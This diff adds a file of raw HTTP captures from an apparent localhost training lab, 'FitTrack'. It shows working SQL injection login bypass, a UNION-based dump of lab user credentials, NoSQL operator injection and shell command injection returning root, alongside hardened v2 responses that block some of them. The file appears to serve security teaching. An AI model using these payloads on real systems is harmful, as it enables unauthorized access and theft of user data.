@@ -1,0 +1,82 @@
+Raw HTTP request/response captures - FitTrack injection lab
+Generated against http://127.0.0.1:5000 (localhost lab only). Bodies trimmed for readability.
+============================================================================
+
+### SQLi auth bypass (vulnerable v1) ###
+--- REQUEST ---
+POST /api/v1/login   body: {"username":"admin'--","password":"x"}
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:22:07 GMT
+Content-Type: application/json
+Content-Length: 110
+Connection: close
+
+{"message":"login successful","token":"fake-jwt-for-admin","user":{"id":1,"role":"admin","username":"admin"}}
+
+### Same payload against hardened v2 (blocked) ###
+--- REQUEST ---
+POST /api/v2/login   body: {"username":"admin'--","password":"x"}
+--- RESPONSE ---
+HTTP/1.1 400 BAD REQUEST
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:22:07 GMT
+Content-Type: application/json
+Content-Length: 26
+Connection: close
+
+{"error":"invalid input"}
+
+============================================================================
+### SQLi UNION data extraction (vulnerable v1) ###
+--- REQUEST ---
+GET /api/v1/workouts/search?activity=running' UNION SELECT id,username,password,email FROM users--
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:22:07 GMT
+Content-Type: application/json
+Content-Length: 508
+Connection: close
+
+{"results":[{"activity":"admin","calories":"admin@fittrack.local","duration_min":"Adm1n!FitTrack","id":1},{"activity":"running","calories":320,"duration_min":30,"id":1},{"activity":"alice","calories":"alice@fittrack.local","duration_min":"alicepass123","id":2},{"activity":"bob","calories":"bob@fittrack.local","duration_min":"b0bRuns5k","id":3},{"activity":"coach_carla","calories":"carla@fittrack.local","duration_min":"C4rlaCoach!","id":4},{"activity":"running","calories":270,"duration_min":25,"id":4}]}
+
+============================================================================
+### NoSQLi operator injection (vulnerable v1) ###
+--- REQUEST ---
+POST /api/v1/profile/login   body: {"username":"admin","pin":{"$ne":""}}
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:22:07 GMT
+Content-Type: application/json
+Content-Length: 138
+Connection: close
+
+{"message":"profile unlocked","profile":{"api_key":"FT-ADMIN-7f3c9e","pin":"9931","plan":"enterprise","username":"admin","weight_kg":82}}
+
+============================================================================
+### OS command injection (vulnerable v1) ###
+--- REQUEST ---
+POST /api/v1/devices/ping   body: {"host":"127.0.0.1; id"}
+--- RESPONSE ---
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:22:07 GMT
+Content-Type: application/json
+Content-Length: 143
+Connection: close
+
+{"command":"ping -c 1 -W 1 127.0.0.1; id","rc":0,"stderr":"/bin/sh: 1: ping: not found\n","stdout":"uid=0(root) gid=0(root) groups=0(root)\n"}
+
+### Same payload against hardened v2 (blocked) ###
+--- RESPONSE ---
+HTTP/1.1 400 BAD REQUEST
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sat, 19 Dec 2026 21:22:08 GMT
+Content-Type: application/json
+Content-Length: 39
+Connection: close
+
+{"error":"host must be an IP address"}
